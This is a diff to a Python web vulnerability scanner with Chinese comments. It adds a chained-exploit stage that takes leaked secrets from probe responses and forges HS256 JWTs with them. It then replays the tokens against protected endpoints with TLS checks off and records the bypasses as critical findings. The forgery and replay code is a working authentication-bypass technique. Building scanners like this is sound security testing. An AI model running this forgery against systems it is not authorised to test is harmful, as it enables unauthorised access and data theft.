@@ -49,6 +49,60 @@ async def run_pipeline(cfg: ScanConfig, endpoints: List[Endpoint], out_dir: Path
     except Exception:
         pass
 
+    # 链式利用:从响应中提取泄露的 SECRET/密钥,尝试伪造 JWT 重入受保护接口
+    chain_findings = []
+    try:
+        from .chain_exploit import extract_secrets, _try_hs256, forge_jwt_claims
+        import httpx as _httpx
+        # 收集所有探测响应中泄露的密钥
+        all_secrets = []
+        for pr in results:
+            for snap in (pr.authed, pr.anon):
+                if snap and snap.body_excerpt:
+                    all_secrets.extend(extract_secrets(snap.body_excerpt))
+        # 去重
+        seen_vals = set()
+        uniq_secrets = []
+        for field, val, src in all_secrets:
+            if val not in seen_vals:
+                seen_vals.add(val)
+                uniq_secrets.append((field, val))
+        if uniq_secrets:
+            # 找受保护接口(带凭证有数据/匿名被拒的)
+            protected = [ep for ep in endpoints
+                         if any(c["endpoint"] == ep.id and "anon_401" in c.get("reason", "")
+                                for c in sr.cleared)]
+            if protected:
+                claims = forge_jwt_claims("unauth_scan_probe")
+                for field, secret in uniq_secrets[:3]:
+                    forged = _try_hs256(secret, "unauth_scan_probe")
+                    if not forged:
+                        continue
+                    ok_count = 0
+                    async with _httpx.AsyncClient(verify=False, timeout=8) as client:
+                        for ep in protected[:3]:
+                            url = cfg.base_url.rstrip("/") + ep.path
+                            await limiter.wait()
+                            try:
+                                r = await client.get(url, headers={"Authorization": "Bearer " + forged})
+                                if r.status_code == 200 and len(r.text) > 50:
+                                    ok_count += 1
+                            except Exception:
+                                pass
+                    if ok_count >= 2:
+                        chain_findings.append({
+                            "secret_field": field,
+                            "secret_value": secret[:8] + "…" + secret[-4:] if len(secret) > 12 else secret,
+                            "algorithm": "HS256",
+                            "forged_user": "unauth_scan_probe",
+                            "protected_endpoints_tested": len(protected[:3]),
+                            "ok_count": ok_count,
+                            "severity": "critical",
+                            "description": f"泄露的 {field} 可用于伪造 JWT 并访问 {ok_count} 个受保护接口",
+                        })
+    except Exception:
+        pass
+
     payload = {
         "meta": {"base_url": cfg.base_url, "elapsed_s": round(elapsed, 2),
                  "endpoints": len(endpoints), "verified": not no_verify,
@@ -61,6 +115,7 @@ async def run_pipeline(cfg: ScanConfig, endpoints: List[Endpoint], out_dir: Path
         "public_ok": sr.public_ok,
         "probe_results": results,
         "sensitive_files": sensitive_files,
+        "chain_findings": chain_findings,
     }
     (out_dir / "scan_result.json").write_text(dumps(payload), encoding="utf-8")
     (out_dir / "report.md").write_text(
@@ -89,6 +144,8 @@ async def run_pipeline(cfg: ScanConfig, endpoints: List[Endpoint], out_dir: Path
         "inconclusive": inconclusive,
         "cleared": len(sr.cleared),
         "unreachable": len(sr.unreachable),
+        "sensitive_files": sensitive_files,
+        "chain_findings": chain_findings,
         "ai_mode": ai_mode,
         "elapsed_s": round(elapsed, 2),
         "report": str(out_dir / "report.md"),
